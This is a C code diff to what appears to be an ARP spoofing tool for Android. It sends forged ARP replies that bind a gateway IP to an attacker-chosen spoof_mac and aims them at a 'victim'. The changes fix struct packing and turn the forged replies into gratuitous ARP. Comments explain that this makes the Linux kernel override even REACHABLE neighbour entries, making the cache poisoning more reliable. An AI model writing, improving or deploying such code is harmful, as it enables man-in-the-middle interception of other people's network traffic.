@@ -48,6 +48,10 @@
 /* libc (avoids net/if.h vs linux/if.h clash on the host). */
 int if_nametoindex(const char *ifname);
 
+/* Wire format is 1-byte packed: uint32_t after uint8_t[6] must not get
+ * 2 pad bytes (verified: arm64 aarch64-linux-android clang aligns the
+ * uint32_t to 4, silently corrupting the frame). */
+#pragma pack(push, 1)
 struct arp_msg {
   uint16_t hw;      /* 1 = Ethernet */
   uint16_t proto;   /* 0x0800 = IPv4 */
@@ -59,6 +63,8 @@ struct arp_msg {
   uint8_t tha[6];
   uint32_t tpa;
 };
+#pragma pack(pop)
+_Static_assert(sizeof(struct arp_msg) == ARP_HDR_LEN, "arp_msg must be 28 bytes");
 
 static volatile sig_atomic_t g_stop = 0;
 
@@ -216,8 +222,11 @@ static int read_neigh(uint32_t ip, uint8_t out[6])
     char laddr[32] = {0};
     char mac[32] = {0};
     unsigned int flags = 0;
-    if (sscanf(line, "%31s %x %31s", laddr, &flags, mac) == 3 &&
-        flags == 2 /* ARPCACHE_avail */ && strcmp(laddr, ipstr) == 0) {
+    /* /proc/net/arp: IP, HW type, Flags, HW address, Mask, Device.
+     * REACHABLE prints 0x2; a PERMANENT entry prints 0x6 (VALID|REACHABLE
+     * view) — accept both, the MAC is what matters. */
+    if (sscanf(line, "%31s %*x %x %31s", laddr, &flags, mac) == 3 &&
+        (flags & 2) /* ATF_COM bit: REACHABLE(0x2) and PERMANENT(0x6) both set it */ && strcmp(laddr, ipstr) == 0) {
       parse_mac(mac, out);
       found = 1;
       break;
@@ -354,6 +363,9 @@ int main(int argc, char **argv)
     if (t - last_ka >= keepalive_ms) {
       last_ka = t;
       if (!unicast_only) {
+        /* Proper GARP: broadcast reply with tpa == spa and tha == sha.
+         * Kernel arp_process: is_garp => override => accepted even while
+         * the cached entry is REACHABLE (see net/ipv4/arp.c, arp_is_garp). */
         uint8_t out[BUF_LEN];
         uint8_t *o = out;
         memset(o, 0xff, 6);
@@ -369,6 +381,8 @@ int main(int argc, char **argv)
         r->op = htons(2);
         memcpy(r->sha, spoof_mac, 6);
         r->spa = gw_ip;
+        memcpy(r->tha, spoof_mac, 6);
+        r->tpa = gw_ip;
         sendto(fd, out, ETH_HDR_LEN + ARP_HDR_LEN, 0, (void *)&ll, sizeof(ll));
         keepalives++;
       }
@@ -390,7 +404,10 @@ int main(int argc, char **argv)
           r->op = htons(2);
           memcpy(r->sha, spoof_mac, 6);
           r->spa = gw_ip;
-          /* target-unsolicited: tpa = victim, tha zero */
+          /* target-unsolicited GARP: tpa = spa, tha = sha => kernel
+             treats it as GARP (unconditional override), even unicast */
+          memcpy(r->tha, spoof_mac, 6);
+          r->tpa = gw_ip;
           sendto(fd, out, ETH_HDR_LEN + ARP_HDR_LEN, 0, (void *)&ll, sizeof(ll));
           pushes++;
         }
